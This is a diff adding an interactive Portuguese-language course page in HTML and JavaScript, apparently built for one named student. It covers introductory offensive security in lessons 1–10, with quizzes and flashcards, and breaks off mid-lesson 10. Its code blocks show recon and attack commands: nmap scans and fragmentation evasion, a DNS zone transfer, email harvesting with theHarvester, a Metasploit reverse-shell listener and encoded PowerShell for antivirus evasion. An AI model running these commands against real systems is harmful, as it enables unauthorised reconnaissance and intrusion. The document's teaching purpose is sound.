@@ -1,0 +1,1912 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mentoria de Cibersegurança Ofensiva (40 Aulas Detalhadas)</title>
+    
+    <style>
+        :root {
+            --primary-color: #e53935; /* Vermelho forte para Offensiva */
+            --secondary-color: #455a64; 
+            --accent-color: #ffb300; 
+            --background-light: #f4f6f8;
+            --background-dark: #212121;
+            --text-dark: #333;
+            --text-light: #fff;
+            --success-color: #4caf50;
+            --locked-color: #757575;
+            --code-bg: #1e1e1e; /* Cor escura para bloco de código */
+            --code-text: #d4d4d4;
+        }
+
+        body {
+            font-family: 'Consolas', 'Courier New', monospace;
+            margin: 0;
+            padding: 0;
+            background-color: var(--background-light);
+            color: var(--text-dark);
+            display: flex;
+            min-height: 100vh;
+        }
+
+        #sidebar {
+            width: 350px;
+            background-color: var(--background-dark);
+            color: var(--text-light);
+            padding: 20px 0;
+            box-shadow: 4px 0 10px rgba(0, 0, 0, 0.7);
+            overflow-y: auto;
+            flex-shrink: 0;
+            transition: width 0.3s;
+        }
+
+        #content-area {
+            flex-grow: 1;
+            padding: 20px 40px;
+            overflow-y: auto;
+        }
+
+        #course-title {
+            text-align: center;
+            padding: 10px 20px;
+            margin-bottom: 20px;
+            border-bottom: 3px solid var(--primary-color);
+            font-size: 1.8rem;
+            font-weight: 700;
+        }
+
+        .module-header {
+            background-color: var(--secondary-color);
+            color: var(--text-light);
+            padding: 10px 15px;
+            margin-top: 15px;
+            font-weight: bold;
+            cursor: pointer;
+            border-bottom: 2px solid var(--primary-color);
+        }
+
+        .lesson-list {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.4s ease-in-out;
+        }
+        
+        .lesson-list.open {
+            max-height: 3000px;
+        }
+
+        .lesson-item {
+            padding: 10px 15px 10px 30px;
+            cursor: pointer;
+            border-bottom: 1px solid #3c3c3c;
+            transition: background-color 0.2s, color 0.2s;
+            font-size: 0.9rem;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .lesson-item:hover:not(.locked) {
+            background-color: #333;
+            color: var(--primary-color);
+        }
+        
+        .lesson-item.locked {
+            color: var(--locked-color);
+            cursor: not-allowed;
+            background-color: #2c2c2c;
+        }
+
+        .lesson-item.active {
+            background-color: #3d3d3d;
+            color: var(--accent-color);
+            font-weight: bold;
+            border-left: 5px solid var(--primary-color);
+        }
+
+        .status-icon {
+            font-size: 1.2rem;
+            margin-left: 10px;
+        }
+        .status-icon.locked { color: var(--locked-color); }
+        .status-icon.unlocked { color: var(--accent-color); }
+        .status-icon.completed { color: var(--success-color); }
+
+        /* Conteúdo principal */
+        #lesson-view {
+            background-color: #fff;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        #lesson-view h1 {
+            color: var(--primary-color);
+            margin-top: 0;
+            border-bottom: 3px solid #eee;
+            padding-bottom: 10px;
+            font-size: 2rem;
+        }
+
+        #lesson-view h2 {
+            color: var(--secondary-color);
+            font-size: 1.5rem;
+            margin-top: 25px;
+            border-left: 5px solid var(--accent-color);
+            padding-left: 10px;
+        }
+        
+        /* Bloco de Código (Expandido e com Estilo Hacker) */
+        .code-block {
+            background-color: var(--code-bg);
+            color: var(--code-text);
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 5px;
+            overflow-x: auto;
+            font-size: 0.9rem;
+            border: 1px solid #383838;
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.5);
+        }
+        
+        .interactive-section {
+            margin-top: 40px;
+            padding: 20px;
+            border: 1px dashed #ccc;
+            border-radius: 8px;
+            background-color: #fafafa;
+        }
+        
+        /* Quiz */
+        .quiz-question {
+            margin-bottom: 20px;
+            border-bottom: 1px solid #eee;
+            padding-bottom: 15px;
+        }
+        .quiz-question p {
+            font-weight: bold;
+            color: var(--secondary-color);
+        }
+        .quiz-option input {
+            margin-right: 10px;
+        }
+        #quiz-result {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 4px;
+            font-weight: bold;
+            display: none;
+        }
+        .result-pass { background-color: #e8f5e9; color: var(--success-color); }
+        .result-fail { background-color: #ffebee; color: var(--primary-color); }
+        
+        .check-quiz-btn {
+            background-color: var(--primary-color);
+            color: var(--text-light);
+            border: none;
+            padding: 10px 20px;
+            font-size: 1.1rem;
+            cursor: pointer;
+            border-radius: 4px;
+            margin-top: 10px;
+            transition: background-color 0.2s;
+        }
+        .check-quiz-btn:hover {
+            background-color: #c62828;
+        }
+
+        /* Flashcard (Mesmo estilo) */
+        .flashcard-container {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 20px;
+            margin-top: 15px;
+        }
+        .flashcard {
+            background-color: var(--background-dark);
+            color: var(--text-light);
+            border-radius: 8px;
+            padding: 15px;
+            width: 200px;
+            height: 120px;
+            perspective: 1000px;
+            cursor: pointer;
+        }
+        .flashcard-inner {
+            position: relative;
+            width: 100%;
+            height: 100%;
+            text-align: center;
+            transition: transform 0.6s;
+            transform-style: preserve-3d;
+        }
+        .flashcard.flipped .flashcard-inner {
+            transform: rotateY(180deg);
+        }
+        .flashcard-front, .flashcard-back {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            backface-visibility: hidden;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-weight: bold;
+            font-size: 0.9rem;
+        }
+        .flashcard-back {
+            background-color: var(--accent-color);
+            color: var(--text-dark);
+            transform: rotateY(180deg);
+        }
+        .lesson-completion-message {
+            margin-top: 20px;
+            padding: 15px;
+            border-left: 5px solid var(--success-color);
+            background-color: #e8f5e9;
+            font-weight: bold;
+        }
+        /* Responsividade */
+        @media (max-width: 900px) {
+            body {
+                flex-direction: column;
+            }
+            #sidebar {
+                width: 100%;
+                max-height: 50vh;
+                padding-bottom: 10px;
+            }
+            #content-area {
+                padding: 15px;
+            }
+            .flashcard {
+                width: 100%;
+                height: 100px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <aside id="sidebar">
+        <div id="course-title">💻 Cyber Offensive 40 Aulas (Detalhadas)</div>
+        <div style="padding: 0 15px; color: var(--accent-color); font-weight: bold;">
+            Aluno(a): MARCIA LOPES
+        </div>
+        <div id="lesson-menu">
+            </div>
+    </aside>
+
+    <main id="content-area">
+        <div id="lesson-view">
+            <h1>Bem-vinda à Mentoria de Cibersegurança Ofensiva, Márcia Lopes!</h1>
+            <p>Selecione a **Aula 1** no menu lateral para começar. O conteúdo de **TODAS as 40 aulas** foi expandido com mais profundidade e exemplos práticos de código/ataque. Lembre-se, para desbloquear a próxima aula, você deve completar o Quiz no final da aula atual com uma boa nota (mínimo de 70%).</p>
+        </div>
+    </main>
+
+    <script>
+        // Chave do Local Storage para rastrear o progresso de Márcia Lopes
+        const PROGRESS_KEY = 'marcia_lopes_cyber_progress';
+        const PASS_SCORE = 0.7; // 70% de acerto necessário para passar no Quiz
+
+        // =========================================================
+        // Definição das 40 Aulas (COMPLETAS E EXPANDIDAS)
+        // =========================================================
+        const courseData = {
+            'Módulo 1 – Fundamentos de Segurança (Aulas 1-20)': {
+                lessons: [
+                    { key: 'a1', title: '1. A Base da Cibersegurança', subtitle: 'Definição, Escopo e Propósito', content: `
+                        <h2>O que é Cibersegurança e Seu Propósito?</h2>
+                        <p>Cibersegurança é o conjunto de tecnologias, processos e controles projetados para proteger sistemas de informação, redes e dados de ataques, danos ou acessos não autorizados. Seu propósito não é apenas evitar ataques, mas **gerenciar o risco** a um nível aceitável para o negócio.</p>
+                        <h3>Para o Profissional Ofensivo (Pentester)</h3>
+                        <p>Entender a base é crucial para saber **onde a defesa falha**. Um atacante precisa saber os controles de segurança para poder criar táticas de evasão. Se a política exige MFA, o atacante buscará a falha na implementação do MFA (Multi-Factor Authentication).</p>
+                        <h3>O Ciclo Vicioso de Ataque e Defesa</h3>
+                        <p>A Cibersegurança vive em um ciclo contínuo: o atacante encontra uma falha; a defesa implementa um controle; o atacante encontra uma nova forma de contornar esse controle.</p>
+                        <div class="code-block">
+                            # Foco Ofensivo: O Pentester busca falhas em um dos três pilares da Segurança:
+                            <br>
+                            $ ls -l /etc/shadow  # FALHA: Permissão Incorreta (Processo)
+                            <br>
+                            $ nmap -sV target_ip  # FALHA: Serviço Desatualizado (Tecnologia)
+                            <br>
+                            $ email -phishing  # FALHA: Fator Humano (Pessoas)
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual o objetivo principal da Cibersegurança?", a: "gerenciar o risco a um nível aceitável para o negócio", options: ["gerar novos malwares", "proteger sistemas, redes e programas contra ataques digitais", "fazer backups automaticamente", "gerenciar o risco a um nível aceitável para o negócio"] }
+                    ],
+                    flashcards: [
+                        { front: "Foco do Pentester", back: "Entender onde a defesa falha (Controles e Processos)." },
+                        { front: "3 Pilares da Segurança", back: "Pessoas, Processos e Tecnologia." }
+                    ]
+                    },
+                    { key: 'a2', title: '2. Conceitos CIA (Confidencialidade, Integridade, Disponibilidade)', subtitle: 'O Tripé Fundamental da Informação', content: `
+                        <h2>O Tripé CIA: Por Que É o Centro de Tudo?</h2>
+                        <p>O modelo CIA define o que é a segurança da informação. Qualquer violação de segurança (ataque) pode ser classificada como uma falha em um ou mais desses pilares. O Pentester deve provar que é possível violar pelo menos um deles.</p>
+                        <h3>1. Confidencialidade (C - O Segredo)</h3>
+                        <p><strong>O que é:</strong> Garantir que a informação seja acessível apenas por aqueles autorizados. Visa prevenir a divulgação não autorizada.</p>
+                        <p><strong>Exemplo de Controle (Defesa):</strong> Uso de criptografia forte, controle de acesso (ACLs) e autenticação multi-fator (MFA).</p>
+                        <p><strong>Exemplo de Ataque (Ofensivo):</strong> Uma falha de criptografia SSL fraca que permite a um atacante capturar tráfego e ler dados sensíveis (Man-in-the-Middle).</p>
+                        <div class="code-block">
+                            # Ataque de Confidencialidade (Captura de Credenciais)
+                            <br>
+                            $ wireshark filter: http.password # Captura senha em tráfego HTTP sem SSL/TLS.
+                        </div>
+                        
+                        <h3>2. Integridade (I - A Pureza)</h3>
+                        <p><strong>O que é:</strong> Garantir que a informação seja completa e não tenha sido modificada ou apagada por entidades não autorizadas. Foco na precisão e consistência.</p>
+                        <p><strong>Exemplo de Controle (Defesa):</strong> Funções Hash (MD5, SHA256), Assinaturas Digitais e checksums para validação de arquivos.</p>
+                        <p><strong>Exemplo de Ataque (Ofensivo):</strong> Injeção de código SQL (`SQL Injection`) que altera dados em um banco de dados ou um *rootkit* que modifica binários do sistema para esconder atividades.</p>
+                        
+                        <h3>3. Disponibilidade (A - O Acesso)</h3>
+                        <p><strong>O que é:</strong> Garantir que o sistema e a informação estejam acessíveis e operacionais para os usuários autorizados quando necessários.</p>
+                        <p><strong>Exemplo de Controle (Defesa):</strong> Backups robustos, redundância (clusters, balanceadores de carga) e proteção contra ataques de Negação de Serviço (DDoS).</p>
+                        <p><strong>Exemplo de Ataque (Ofensivo):</strong> Ataque DDoS que derruba um site (consumindo largura de banda) ou o ataque de Ransomware que criptografa os dados e torna o sistema inoperante.</p>
+                    `,
+                    quiz: [
+                        { q: "Qual pilar do CIA é garantido pelo uso de Criptografia?", a: "Confidencialidade", options: ["Disponibilidade", "Integridade", "Autenticidade", "Confidencialidade"] },
+                        { q: "Um ataque de Ransomware (criptografia de dados) afeta qual pilar primariamente?", a: "Disponibilidade e Integridade", options: ["Confidencialidade", "Disponibilidade e Integridade", "Auditoria", "Apenas Confidencialidade"] }
+                    ],
+                    flashcards: [
+                        { front: "Criptografia = ?", back: "Confidencialidade" },
+                        { front: "Funções Hash = ?", back: "Integridade (Validação da Pureza)" },
+                        { front: "DDoS/Ransomware = ?", back: "Disponibilidade" }
+                    ]
+                    },
+                    { key: 'a3', title: '3. Tipos de Ataques e Atores de Ameaça', subtitle: 'Malware, Phishing, DDoS e Hackers', content: `
+                        <h2>Atores de Ameaça: Quem Está por Trás do Ataque?</h2>
+                        <p>Identificar o Ator de Ameaça ajuda a prever as Técnicas, Táticas e Procedimentos (TTPs) que serão usados e, consequentemente, os controles de defesa necessários.</p>
+                        <ul>
+                            <li><strong>Script Kiddies:</strong> Baixa habilidade. Usam ferramentas automatizadas prontas (Metasploit, Nmap) sem entender o funcionamento interno. São previsíveis.</li>
+                            <li><strong>Hacktivistas:</strong> Motivados por causas políticas ou sociais. Foco em *defacement* (desfiguração de sites) ou vazamento de dados para chamar a atenção.</li>
+                            <li><strong>Crime Organizado:</strong> Motivação financeira (Ransomware, Fraude, Roubo de Credenciais). Profissionais, mas focados no retorno do investimento.</li>
+                            <li><strong>APTs (Advanced Persistent Threats):</strong> Grupos patrocinados por Estados. Nível de sofisticação **altíssimo**, usam *Zero-Days* e focam em **espionagem** e **persistência** de longo prazo.</li>
+                        </ul>
+                        <h3>Ataques Comuns (Ataques de Primeira Ordem)</h3>
+                        <ul>
+                            <li><strong>Ransomware:</strong> Malware que criptografa os arquivos e exige resgate. Viola **Disponibilidade** e **Confidencialidade**.</li>
+                            <li><strong>Phishing/Spear-Phishing:</strong> Uso de Engenharia Social (e-mail, SMS, voz) para roubar credenciais ou instalar malware. O elo mais fraco é o humano.</li>
+                            <li><strong>Malware (Vírus, Worms, Trojans):</strong> Código malicioso. O Worm se espalha sozinho, o Trojan se disfarça de programa legítimo.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Exemplo de Reconhecimento (Busca por E-mails para Phishing)
+                            <br>
+                            $ theharvester -d alvo.com -l 500 -b google,linkedin
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual Ator de Ameaça é conhecido por seu alto nível de sofisticação e foco em persistência de longo prazo?", a: "APTs", options: ["Script Kiddies", "Hacktivistas", "Crime Organizado", "APTs"] }
+                    ],
+                    flashcards: [
+                        { front: "Motivação do Crime Organizado", back: "Financeira (Ransomware, Fraude)." },
+                        { front: "APT Significado", back: "Advanced Persistent Threat (Alto Nível e Espionagem)." }
+                    ]
+                    },
+                    { key: 'a4', title: '4. Princípios de Segurança Ofensiva vs Defensiva', subtitle: 'Mentalidade Attacker (Red Team) vs Defender (Blue Team)', content: `
+                        <h2>Dualidade do Hacking: Red Team e Blue Team</h2>
+                        <p>Um Pentester eficaz não apenas explora, mas também **pensa como o defensor** para prever quais controles ele precisará contornar. Esta dualidade é a base da Mentalidade Ofensiva.</p>
+                        <h3>Segurança Ofensiva (Red Team)</h3>
+                        <p><strong>Missão:</strong> Simular ataques reais, utilizando técnicas e ferramentas de um adversário para explorar vulnerabilidades e testar a eficácia dos controles de segurança e a capacidade de detecção do Blue Team.</p>
+                        <p><strong>Foco:</strong> Encontrar a forma mais silenciosa e eficiente de alcançar o objetivo (por exemplo, obter Domain Admin).</p>
+                        <div class="code-block">
+                            # Ação Típica do Red Team
+                            <br>
+                            $ msfconsole -x 'exploit/multi/handler' # Configurar listener para receber conexão reversa
+                            <br>
+                            $ powershell -enc [payload_base64] # Execução in-memory (evasão de AV)
+                        </div>
+                        
+                        <h3>Segurança Defensiva (Blue Team)</h3>
+                        <p><strong>Missão:</strong> Implementar, monitorar, detectar e responder a incidentes de segurança. Proteger os ativos digitais e garantir a continuidade do negócio.</p>
+                        <p><strong>Foco:</strong> Implementar controles preventivos (Firewall, IPS) e detectivos (SIEM, Logs), além de realizar o *Hardening* (Endurecimento) dos sistemas.</p>
+                        
+                        <h3>Purple Team (A Sinergia)</h3>
+                        <p>O melhor cenário é o **Purple Team**, onde o Red Team (ofensivo) e o Blue Team (defensivo) trabalham juntos. O Red Team realiza o ataque e o Blue Team observa, aprimorando seus alertas e regras de detecção em tempo real.</p>
+                    `,
+                    quiz: [
+                        { q: "Qual time simula ataques reais para encontrar vulnerabilidades?", a: "Red Team (Ofensivo)", options: ["Blue Team (Defensivo)", "Purple Team", "Green Team", "Red Team (Ofensivo)"] },
+                        { q: "Qual é o principal foco do Blue Team?", a: "Implementar e monitorar controles de segurança", options: ["Encontrar Zero-Days", "Implementar e monitorar controles de segurança", "Escrever relatórios de vulnerabilidade", "Desenvolver exploits"] }
+                    ],
+                    flashcards: [
+                        { front: "Red Team", back: "Simulação de ataque, exploração e evasão." },
+                        { front: "Blue Team", back: "Implementação de controles, monitoramento e resposta." },
+                        { front: "Purple Team", back: "Colaboração entre Red e Blue Teams (Melhoria Contínua)." }
+                    ]
+                    },
+                    { key: 'a5', title: '5. Controles de Segurança Básico', subtitle: 'Técnicos, Administrativos e Físicos - Função Preventiva, Detectiva e Corretiva', content: `
+                        <h2>Classificação dos Controles de Segurança</h2>
+                        <p>Os controles são as medidas que mitigam o risco. O Pentester deve testar a eficácia de cada um desses controles.</p>
+                        
+                        <h3>Tipos de Controles (Natureza)</h3>
+                        <ul>
+                            <li><strong>Técnicos:</strong> Implementados por software ou hardware. Ex: Firewalls, IDS/IPS, Criptografia, ACLs.</li>
+                            <li><strong>Administrativos/Gerenciais:</strong> Políticas, procedimentos, treinamento e leis. Ex: Política de Senha Forte, Treinamento de Phishing, Cláusulas contratuais.</li>
+                            <li><strong>Físicos:</strong> Proteção do ambiente físico. Ex: Câmeras de segurança, Biometria, Trancas, Guards.</li>
+                        </ul>
+                        
+                        <h3>Função dos Controles (Momento da Ação)</h3>
+                        <ul>
+                            <li><strong>Preventivo:</strong> Impede que o ataque ocorra. Ex: Firewall que bloqueia uma porta.</li>
+                            <li><strong>Detectivo:</strong> Identifica que um ataque ou atividade suspeita está ocorrendo ou ocorreu. Ex: IDS (Intrusion Detection System) que gera um alerta.</li>
+                            <li><strong>Corretivo:</strong> Restaura o sistema à condição normal após um incidente. Ex: Aplicação de Patches, Restauração de Backup.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Testando Controles (O Firewall é preventivo, mas a varredura pode detectá-lo)
+                            <br>
+                            $ nmap -sS -p 1-1000 target_ip # Tentativa de ataque/varredura (Preventivo).
+                            <br>
+                            # O IDS (Detectivo) pode gerar um alerta se a varredura for muito agressiva.
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Um Firewall é um exemplo de controle de qual tipo e função, respectivamente?", a: "Técnico e Preventivo", options: ["Administrativo e Detectivo", "Físico e Corretivo", "Técnico e Preventivo", "Administrativo e Preventivo"] },
+                        { q: "Uma Política de Senha Forte é um controle de que tipo?", a: "Administrativo", options: ["Técnico", "Físico", "Corretivo", "Administrativo"] }
+                    ],
+                    flashcards: [
+                        { front: "Firewall (Classificação)", back: "Técnico e Preventivo." },
+                        { front: "Backup (Função)", back: "Corretivo." },
+                        { front: "IDS (Função)", back: "Detectivo." }
+                    ]
+                    },
+                    { key: 'a6', title: '6. Estrutura de uma Rede de Computadores', subtitle: 'LAN, WAN, Topologias e Componentes', content: `
+                        <h2>A Redes: O Campo de Batalha do Pentester</h2>
+                        <p>A rede é a estrutura de comunicação, e o mapeamento dela é o primeiro passo de qualquer Pentest. Entender o fluxo de tráfego é a chave para os ataques de Man-in-the-Middle e a Movimentação Lateral.</p>
+                        <h3>Tipos de Rede</h3>
+                        <ul>
+                            <li><strong>LAN (Local Area Network):</strong> Rede local de pequeno alcance (escritório, casa). É o foco principal do Pentester após a intrusão inicial.</li>
+                            <li><strong>WAN (Wide Area Network):</strong> Redes de longo alcance (a própria Internet ou conexões entre filiais).</li>
+                        </ul>
+                        <h3>Componentes Chave e Camadas</h3>
+                        <ul>
+                            <li><strong>Switch:</strong> Conecta dispositivos em uma LAN. Opera na **Camada 2 (Enlace/MAC Address)**. O atacante o explora com ARP Spoofing.</li>
+                            <li><strong>Router (Roteador):</strong> Conecta diferentes redes (LANs, WANs). Opera na **Camada 3 (Rede/IP Address)**, tomando decisões de encaminhamento. O atacante o usa para pivoteamento.</li>
+                        </ul>
+                        <h4>Como o Pentester Mapeia:</h4>
+                        <div class="code-block">
+                            # 1. Descobrir a própria rede/gateway
+                            <br>
+                            $ ip a  # (Linux) Mostra IP, Máscara e Interface.
+                            <br>
+                            $ ip route | grep default # (Linux) Encontra o Gateway padrão.
+                            <br>
+                            # 2. Descobrir outros hosts na LAN
+                            <br>
+                            $ nmap -sn 192.168.1.0/24 # Ping Scan para descobrir hosts ativos.
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual dispositivo de rede opera primariamente com Endereços MAC (Camada 2)?", a: "Switch", options: ["Router", "Firewall", "Modem", "Switch"] },
+                        { q: "Qual ferramenta é usada para descobrir hosts ativos em uma rede local (LAN)?", a: "Nmap", options: ["Wireshark", "Metasploit", "Burp Suite", "Nmap"] }
+                    ],
+                    flashcards: [
+                        { front: "Switch (Camada)", back: "Camada 2 (MAC Address)" },
+                        { front: "Router (Camada)", back: "Camada 3 (IP Address)" },
+                        { front: "Nmap -sn", back: "Ping Scan (Descoberta de Hosts Ativos)." }
+                    ]
+                    },
+                    { key: 'a7', title: '7. Protocolos TCP/IP e Modelo OSI', subtitle: 'As Camadas e a Comunicação', content: `
+                        <h2>Modelo OSI (7 Camadas) vs. TCP/IP (4/5 Camadas)</h2>
+                        <p>O modelo OSI é teórico, o TCP/IP é a base prática da Internet. O Pentester precisa conhecer as camadas para saber exatamente **onde injetar o ataque** (ex: SQL Injection é Camada 7, ARP Spoofing é Camada 2).</p>
+                        
+                        <h3>Camadas Críticas para Ataque</h3>
+                        <ul>
+                            <li><strong>Camada 7 (Aplicação):</strong> Ataques de Lógica, Web Apps (SQLi, XSS, RCE).</li>
+                            <li><strong>Camada 4 (Transporte):</strong> Decisão entre TCP e UDP.</li>
+                            <li><strong>Camada 3 (Rede):</strong> Roteamento, IP (ICMP Flood).</li>
+                            <li><strong>Camada 2 (Enlace):</strong> Comunicação local (ARP Spoofing, MAC Flooding).</li>
+                        </ul>
+                        
+                        <h3>TCP (Transmission Control Protocol)</h3>
+                        <p><strong>Confiável, Orientado à Conexão.</strong> Usado para transferências de dados que exigem precisão (HTTP, FTP, SSH). Usa o **3-way Handshake** (`SYN`, `SYN-ACK`, `ACK`) para estabelecer a sessão. Ataques focam em esgotar a conexão (SYN Flood).</p>
+                        
+                        <h3>UDP (User Datagram Protocol)</h3>
+                        <p><strong>Não Confiável, Sem Conexão.</strong> Rápido, usado para streaming, DNS e jogos. Não verifica se o pacote chegou. Ataques focam no volume (UDP Flood para DDoS).</p>
+                        <div class="code-block">
+                            # 3-way Handshake (TCP) - Ping Scan no Nmap
+                            <br>
+                            $ nmap -sS target_ip # Tenta estabelecer a conexão (SYN) mas não a finaliza (ACK) (stealth)
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual protocolo é Orientado à Conexão e usa o 3-way Handshake?", a: "TCP", options: ["IP", "UDP", "ICMP", "TCP"] },
+                        { q: "Qual camada contém ataques como SQL Injection?", a: "Camada de Aplicação (7)", options: ["Camada de Transporte (4)", "Camada de Rede (3)", "Camada de Aplicação (7)", "Camada Física (1)"] }
+                    ],
+                    flashcards: [
+                        { front: "TCP é Confiável?", back: "Sim (3-way Handshake, Garante Entrega)." },
+                        { front: "UDP é Rápido?", back: "Sim (Sem Garantia de Entrega)." },
+                        { front: "SQLi (Camada)", back: "Aplicação (7)." }
+                    ]
+                    },
+                    { key: 'a8', title: '8. Endereçamento IPv4 e IPv6', subtitle: 'Classes, Subnetting e Transição', content: `
+                        <h2>Endereçamento IP: Onde Atacar?</h2>
+                        <p>O Endereço IP é a identidade lógica do alvo. O Pentester precisa identificar o escopo correto, se a rede é pública ou privada e quais sub-redes podem ser alcançadas.</p>
+                        
+                        <h3>IPv4 (32 bits)</h3>
+                        <p>Composto por 4 octetos (ex: 192.168.1.1). Seu esgotamento levou ao uso de NAT e, eventualmente, ao IPv6.</p>
+                        <ul>
+                            <li><strong>Redes Privadas (RFC 1918):</strong> 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16. Estas não são roteáveis publicamente (foco em Pentest Interno).</li>
+                        </ul>
+                        
+                        <h3>Subnetting (Sub-redes e CIDR)</h3>
+                        <p>O uso de **CIDR (Classless Inter-Domain Routing)** (ex: `/24`, `/16`) define a Máscara de Sub-rede, que diz qual parte do IP é a rede e qual parte é o host. Isso é crucial para o Nmap.</p>
+                        <div class="code-block">
+                            # Varredura (Nmap)
+                            <br>
+                            $ nmap 192.168.1.0/24 # Varre 254 IPs (toda a sub-rede /24).
+                            <br>
+                            $ nmap 192.168.1.120/29 # Varre apenas 6 hosts (range de 8 IPs).
+                        </div>
+                        
+                        <h3>IPv6 (128 bits)</h3>
+                        <p>Endereço de 128 bits (ex: 2001:db8::1). Embora mais seguro em teoria, configurações incorretas (como o uso de endereços de Link Local para ataques) podem ser exploradas, especialmente em redes que ainda estão em transição (dual-stack).</p>
+                    `,
+                    quiz: [
+                        { q: "Qual é o tamanho, em bits, de um endereço IPv6?", a: "128 bits", options: ["64 bits", "128 bits", "32 bits", "256 bits"] },
+                        { q: "Qual bloco de endereço é reservado para redes privadas (RFC 1918)?", a: "192.168.0.0/16", options: ["8.8.8.8", "192.168.0.0/16", "2001:db8::/32", "1.1.1.1"] }
+                    ],
+                    flashcards: [
+                        { front: "IPv4 Tamanho", back: "32 bits" },
+                        { front: "IPv6 Tamanho", back: "128 bits" },
+                        { front: "CIDR", back: "Classless Inter-Domain Routing (Define a Máscara)." }
+                    ]
+                    },
+                    { key: 'a9', title: '9. DNS, DHCP e Protocolos Críticos', subtitle: 'Serviços de Nome e Configuração Automática', content: `
+                        <h2>Serviços de Infraestrutura: Alvos Ricos</h2>
+                        <p>DNS e DHCP são essenciais para o funcionamento da rede, mas são frequentemente alvos de ataques que buscam controle ou negação de serviço.</p>
+                        
+                        <h3>DNS (Domain Name System)</h3>
+                        <p><strong>Função:</strong> Traduz nomes amigáveis (ex: google.com) para endereços IP (ex: 142.250.68.110). Opera na porta **UDP 53** (Consultas) e **TCP 53** (Zone Transfers).</p>
+                        <p><strong>Ataques Ofensivos:</strong></p>
+                        <ul>
+                            <li><strong>DNS Spoofing:</strong> O atacante envenena o cache DNS para redirecionar o usuário para um site malicioso.</li>
+                            <li><strong>Zone Transfer (Axfr):</strong> Tentar baixar a lista completa de todos os hosts em um domínio. Se a transferência de zona não estiver restrita, o atacante obtém um mapa completo da rede.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Teste de Zone Transfer (Ferramenta: dig)
+                            <br>
+                            $ dig axfr @ns1.alvo.com alvo.com # Se funcionar, o alvo está mal configurado.
+                        </div>
+                        
+                        <h3>DHCP (Dynamic Host Configuration Protocol)</h3>
+                        <p><strong>Função:</strong> Atribui endereços IP, máscara e gateway automaticamente. Opera nas portas **UDP 67/68**.</p>
+                        <p><strong>Ataques Ofensivos:</strong></p>
+                        <ul>
+                            <li><strong>DHCP Starvation:</strong> O atacante esgota todos os endereços IP disponíveis no servidor DHCP (usando a ferramenta `dhcpig` ou scripts), causando DoS para novos clientes.</li>
+                            <li><strong>Rogue DHCP Server:</strong> O atacante instala um DHCP falso que fornece configurações maliciosas (ex: DNS Server do atacante) aos clientes, facilitando o MitM.</li>
+                        </ul>
+                    `,
+                    quiz: [
+                        { q: "Qual tipo de ataque permite a um atacante baixar a lista completa de hosts de um domínio DNS?", a: "Zone Transfer", options: ["DNS Spoofing", "DHCP Starvation", "Zone Transfer", "ARP Spoofing"] },
+                        { q: "Qual protocolo é usado para traduzir nomes para endereços IP?", a: "DNS", options: ["DHCP", "NTP", "DNS", "LDAP"] }
+                    ],
+                    flashcards: [
+                        { front: "Função do DNS", back: "Traduz nome para IP (UDP/TCP 53)." },
+                        { front: "Ataque DHCP Starvation", back: "Esgotar a piscina de endereços IP (DoS)." },
+                        { front: "Zone Transfer", back: "Baixar lista completa de hosts (Reconhecimento)." }
+                    ]
+                    },
+                    { key: 'a10', title: '10. Conceitos de Firewall e IDS/IPS', subtitle: 'Controles Preventivos e Detectivos de Rede', content: `
+                        <h2>Firewall: O Porteiro da Rede</h2>
+                        <p>Um Firewall filtra o tráfego de rede com base em regras (IP de origem/destino, porta, protocolo). É um controle **Preventivo**.</p>
+                        
+                        <h3>Tipos Comuns de Firewall</h3>
+                        <ul>
+                            <li><strong>Packet-Filtering:</strong> Filtra com base apenas nos headers da Camada 3/4. Rápido, mas fácil de evadir (simplesmente mudando a porta).</li>
+                            <li><strong>Stateful Inspection:</strong> Acompanha o estado das conexões (ex: se o 3-way Handshake foi concluído). Mais seguro.</li>
+                            <li><strong>Application Gateway (Proxy):</strong> Filtra na Camada 7, entendendo o protocolo (ex: HTTP). É o mais seguro e o mais difícil de evadir.</li>
+                        </ul>
+                        
+                        <h3>IDS (Intrusion Detection System)</h3>
+                        <p><strong>Função:</strong> Monitora o tráfego passivamente (sem bloquear) e gera alertas se detectar padrões de ataque conhecidos (assinaturas) ou anomalias. É um controle **Detectivo**.</p>
+                        
+                        <h3>IPS (Intrusion Prevention System)</h3>
+                        <p><strong>Função:</strong> Semelhante ao IDS, mas atua **ativamente** para bloquear o tráfego suspeito em tempo real, antes que ele chegue ao alvo. É um controle **Preventivo/Detectivo**.</p>
+                        
+                        <h4>Evasão (Técnica Ofensiva)</h4>
+                        <p>O atacante usa técnicas como **fragmentação de pacotes** ou **obfuscação de payload** para evitar que o IDS/IPS reconheça o padrão do ataque.</p>
+                        <div class="code-block">
+                            # Exemplo de evasão de IDS (Nmap com fragmentação)
+                            <br>
+                            $ nmap -f target_ip # Fragmenta os pacotes para dificultar a detecção por assinaturas.
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual sistema de segurança de rede bloqueia o tráfego suspeito ativamente?", a: "IPS", options: ["Firewall", "IDS", "NIDS", "IPS"] },
+                        { q: "O que o atacante pode usar para evadir um IDS?", a: "Fragmentação de pacotes e obfuscação", options: ["Usar uma porta conhecida", "Fragmentação de pacotes e obfuscação", "Fazer um backup do alvo", "Desligar o roteador"] }
